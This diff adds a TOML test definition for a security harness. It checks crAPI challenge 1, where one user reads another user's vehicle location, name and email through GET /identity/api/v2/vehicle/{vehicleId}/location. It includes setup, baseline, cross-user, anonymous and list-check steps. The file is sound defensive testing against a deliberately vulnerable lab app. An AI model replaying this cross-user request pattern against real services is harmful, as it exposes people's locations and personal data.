@@ -1,0 +1,80 @@
+# crAPI challenge 1: GET /identity/api/v2/vehicle/{vehicleId}/location returns another user's vehicle
+# location, name and email (BOLA). Read-only: the owner's vehicle was added by crapi.sh (crAPI's own
+# VIN + PIN email flow), as a person would.
+format = "vf.test/1"
+
+[test]
+id = "crapi.c1.vehicle-location-bola"
+kind = "test"
+title = "Another user reads a vehicle's location by its id"
+oracle_class = "canary_cross_principal"
+vuln_type = "bola"
+claim = "{attacker} reads the location, name and email of {owner}'s vehicle through GET /identity/api/v2/vehicle/{{vehicleId}}/location"
+attacker = { kind = "other_tenant", principal = "{attacker}" }
+victim = "{owner}"
+asset = { resource = "vehicle", owner = "{owner}" }
+claimed = "read:vehicle@{owner}"
+
+[params]
+owner = { type = "principal", value = "alice" }
+attacker = { type = "principal", value = "bob" }
+api = { type = "door", value = "api" }
+
+# The owner's own vehicle list gives the id (a GUID).
+[[step]]
+id = "owner-vehicle"
+role = "setup"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/identity/api/v2/vehicle/vehicles"
+capture = { vehicle_id = "$[0].uuid" }
+require = { status = [200] }
+
+[[step]]
+id = "baseline"
+role = "baseline"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/identity/api/v2/vehicle/{vehicle_id}/location"
+expect = { oracle = "record_present", fields = { carId = "{vehicle_id}", email = "{owner.email}" } }
+
+[[step]]
+id = "other-user-reads"
+role = "crossing"
+as = "{attacker}"
+door = "{api}"
+method = "GET"
+path = "/identity/api/v2/vehicle/{vehicle_id}/location"
+expect = { oracle = "record_present", fields = { carId = "{vehicle_id}", email = "{owner.email}" } }
+
+[[step]]
+id = "anonymous"
+role = "negative_control"
+as = "anonymous"
+door = "{api}"
+method = "GET"
+path = "/identity/api/v2/vehicle/{vehicle_id}/location"
+expect = { oracle = "record_present", fields = { carId = "{vehicle_id}", email = "{owner.email}" } }
+
+# The app's own vehicle list shows each user only their vehicles: the attacker's doesn't have this one.
+[[step]]
+id = "attacker-vehicle-list"
+role = "intent_door"
+as = "{attacker}"
+door = "{api}"
+method = "GET"
+path = "/identity/api/v2/vehicle/vehicles"
+expect = { oracle = "value_present", value = "{vehicle_id}" }
+
+[impact]
+level = "observed"
+confidentiality = "low"
+integrity = "none"
+availability = "none"
+subsequent = { confidentiality = "none", integrity = "none", availability = "none" }
+
+[replay]
+clean_sessions = 2
+attempts = 1
